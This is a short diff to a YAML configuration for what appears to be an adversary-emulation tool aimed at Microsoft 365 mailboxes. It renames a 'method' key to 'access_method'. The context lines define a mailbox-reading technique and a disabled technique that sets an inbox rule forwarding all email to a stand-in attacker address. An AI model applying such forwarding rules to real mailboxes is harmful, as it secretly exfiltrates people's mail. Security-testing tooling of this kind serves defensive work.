@@ -78,7 +78,7 @@ techniques:
     enabled: True
     parameters:
       auth_method: "client_credentials"
-      method: "graph"
+      access_method: "graph"
       mailbox: "user@example.com"
       limit: 10
 
@@ -86,7 +86,7 @@ techniques:
     enabled: False
     parameters:
       auth_method: "resource_owner"
-      method: "ews"
+      access_method: "ews"
       mailbox: "user@example.com"
       rule_name: "Forward All Emails"
       forward_to: "attacker@example.com"
